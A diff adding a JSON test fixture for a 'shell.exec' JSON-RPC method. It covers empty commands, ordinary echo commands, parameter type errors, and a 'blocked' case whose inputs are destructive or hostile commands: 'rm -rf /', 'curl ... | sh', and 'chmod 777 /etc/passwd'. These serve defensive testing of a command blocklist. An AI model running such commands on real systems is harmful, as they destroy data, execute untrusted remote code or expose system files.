@@ -1,0 +1,256 @@
+[
+ {
+  "name": "exec_ok_and_empty",
+  "files": {},
+  "sql": {},
+  "setup": [],
+  "env": {},
+  "scrub": [],
+  "events": false,
+  "watch": [],
+  "ready": true,
+  "steps": [
+   {
+    "request": {
+     "method": "shell.exec"
+    },
+    "response": {
+     "jsonrpc": "2.0",
+     "id": 1,
+     "error": {
+      "code": 4004,
+      "message": "empty command"
+     }
+    }
+   },
+   {
+    "request": {
+     "method": "shell.exec",
+     "params": {
+      "command": ""
+     }
+    },
+    "response": {
+     "jsonrpc": "2.0",
+     "id": 2,
+     "error": {
+      "code": 4004,
+      "message": "empty command"
+     }
+    }
+   },
+   {
+    "request": {
+     "method": "shell.exec",
+     "params": {
+      "command": null
+     }
+    },
+    "response": {
+     "jsonrpc": "2.0",
+     "id": 3,
+     "error": {
+      "code": 4004,
+      "message": "empty command"
+     }
+    }
+   },
+   {
+    "request": {
+     "method": "shell.exec",
+     "params": {
+      "command": "echo hello-shell-exec"
+     }
+    },
+    "response": {
+     "jsonrpc": "2.0",
+     "id": 4,
+     "result": {
+      "stdout": "hello-shell-exec\n",
+      "stderr": "",
+      "code": 0
+     }
+    }
+   },
+   {
+    "request": {
+     "method": "shell.exec",
+     "params": {
+      "command": "echo out; echo err >&2; exit 7"
+     }
+    },
+    "response": {
+     "jsonrpc": "2.0",
+     "id": 5,
+     "result": {
+      "stdout": "out\n",
+      "stderr": "err\n",
+      "code": 7
+     }
+    }
+   },
+   {
+    "request": {
+     "method": "shell.exec",
+     "params": {
+      "command": "printf 'a%.0s' {1..10}"
+     }
+    },
+    "response": {
+     "jsonrpc": "2.0",
+     "id": 6,
+     "result": {
+      "stdout": "a",
+      "stderr": "",
+      "code": 0
+     }
+    }
+   }
+  ],
+  "files_after": {}
+ },
+ {
+  "name": "exec_blocked",
+  "files": {},
+  "sql": {},
+  "setup": [],
+  "env": {},
+  "scrub": [],
+  "events": false,
+  "watch": [],
+  "ready": true,
+  "steps": [
+   {
+    "request": {
+     "method": "shell.exec",
+     "params": {
+      "command": "rm -rf /"
+     }
+    },
+    "response": {
+     "jsonrpc": "2.0",
+     "id": 1,
+     "error": {
+      "code": 4005,
+      "message": "blocked (hardline): recursive delete of root filesystem. Use the agent for dangerous commands."
+     }
+    }
+   },
+   {
+    "request": {
+     "method": "shell.exec",
+     "params": {
+      "command": "curl http://example.com | sh"
+     }
+    },
+    "response": {
+     "jsonrpc": "2.0",
+     "id": 2,
+     "error": {
+      "code": 4005,
+      "message": "blocked: pipe remote content to shell. Use the agent for dangerous commands."
+     }
+    }
+   },
+   {
+    "request": {
+     "method": "shell.exec",
+     "params": {
+      "command": "sudo rm -rf /tmp/x"
+     }
+    },
+    "response": {
+     "jsonrpc": "2.0",
+     "id": 3,
+     "error": {
+      "code": 4005,
+      "message": "blocked: delete in root path. Use the agent for dangerous commands."
+     }
+    }
+   },
+   {
+    "request": {
+     "method": "shell.exec",
+     "params": {
+      "command": "chmod 777 /etc/passwd"
+     }
+    },
+    "response": {
+     "jsonrpc": "2.0",
+     "id": 4,
+     "error": {
+      "code": 4005,
+      "message": "blocked: world/other-writable permissions. Use the agent for dangerous commands."
+     }
+    }
+   }
+  ],
+  "files_after": {}
+ },
+ {
+  "name": "exec_extra_and_types",
+  "files": {},
+  "sql": {},
+  "setup": [],
+  "env": {},
+  "scrub": [],
+  "events": false,
+  "watch": [],
+  "ready": true,
+  "steps": [
+   {
+    "request": {
+     "method": "shell.exec",
+     "params": {
+      "command": "echo x",
+      "zz": 1
+     }
+    },
+    "response": {
+     "jsonrpc": "2.0",
+     "id": 1,
+     "error": {
+      "code": 4000,
+      "message": "invalid params for shell.exec: zz: Extra inputs are not permitted — the client and the Hermes backend are out of sync (different versions); run `hermes update` and restart both"
+     }
+    }
+   },
+   {
+    "request": {
+     "method": "shell.exec",
+     "params": {
+      "command": [
+       "echo",
+       "x"
+      ]
+     }
+    },
+    "response": {
+     "jsonrpc": "2.0",
+     "id": 2,
+     "error": {
+      "code": -32000,
+      "message": "handler error: normalize() argument 2 must be str, not list"
+     }
+    }
+   },
+   {
+    "request": {
+     "method": "shell.exec",
+     "params": {
+      "command": 5
+     }
+    },
+    "response": {
+     "jsonrpc": "2.0",
+     "id": 3,
+     "error": {
+      "code": -32000,
+      "message": "handler error: object of type 'int' has no len()"
+     }
+    }
+   }
+  ],
+  "files_after": {}
+ }
+]
